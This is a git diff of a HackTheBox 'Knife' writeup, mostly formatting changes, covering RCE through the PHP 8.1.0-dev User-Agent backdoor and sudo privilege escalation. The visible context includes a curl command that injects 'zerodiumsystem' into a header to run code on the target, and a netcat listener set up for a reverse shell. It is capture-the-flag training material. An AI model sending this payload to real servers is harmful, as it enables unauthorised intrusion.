@@ -1,6 +1,8 @@
 ---
 description: >-
-  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev - 'User-Agent' remote code execution [RCE] and abusing Sudoers Privilege (Knife Binary) [privilege escalation], with practical commands, foothold analysis, and privilege escalation notes.
+  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev -
+  'User-Agent' remote code execution [RCE] and abusing Sudoers Privilege (Knife
+  Binary) [privilege escalation], with practical comman
 icon: linux
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Knife HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/347" %}
 
 {% hint style="warning" %}
@@ -93,7 +97,7 @@ on trouve une vulnerabilite associe au user-agent de php de cette version
 A vulnerability in `User-Agent` allows remote code execution.
 
 1. **Simple command execution**\
-Send an HTTP request with a modified `User-Agent`:
+   Send an HTTP request with a modified `User-Agent`:
 
 ```bash
 curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('id');"
@@ -104,7 +108,7 @@ Result: The user group `james` appears in the response.
 <figure><img src="../../../.gitbook/assets/image (969).png" alt=""><figcaption></figcaption></figure>
 
 2. **Obtention d'un reverse shell**\
-Configure a listener on your machine:
+   Configure a listener on your machine:
 
 ```bash
 nc -nvlp 443
